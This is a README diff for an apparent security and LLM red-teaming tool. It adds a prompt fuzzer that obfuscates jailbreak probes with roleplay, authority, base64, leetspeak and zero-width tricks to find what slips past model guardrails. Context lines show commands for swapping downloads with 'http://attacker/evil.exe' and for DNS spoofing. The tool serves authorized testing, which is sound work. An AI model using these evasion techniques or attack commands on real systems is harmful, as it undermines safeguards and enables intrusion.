@@ -62,6 +62,9 @@ attack as you use it.
   matching. Falls back to a heuristic if the judge can't decide — never a silent pass.
 - **Multi-model benchmark** — run the whole suite across several models and get a
   ranked resilience leaderboard (`netra benchmark`).
+- **Prompt fuzzer** — mutate each probe (roleplay, authority, prefix, base64,
+  leetspeak, zero-width) and measure the attack-success rate per probe, so you can
+  see which obfuscation actually slips past a model's guardrails (`netra fuzz`).
 - **Learn mode** — what / how / detect / defend / still-relevant for each technique.
 - **Local AI** — everything AI runs through Ollama: free, offline, no API keys, no token cost.
 - **Safety first** — a non-skippable authorization gate; active tools refuse to run headless without `--i-am-authorized`.
@@ -118,6 +121,7 @@ netra intercept .exe http://attacker/evil.exe --port 8080 --i-am-authorized
 netra dns example.com 10.0.0.5 --port 53 --i-am-authorized
 netra redteam --model qwen3:8b --judge-model qwen3:14b --report report.md
 netra benchmark --models qwen3:8b,qwen3:14b --judge-model qwen3:14b --report leaderboard.md
+netra fuzz --model qwen3:8b --judge-model qwen3:14b --report fuzz.md
 ```
 
 Pick the model without flags via env vars:
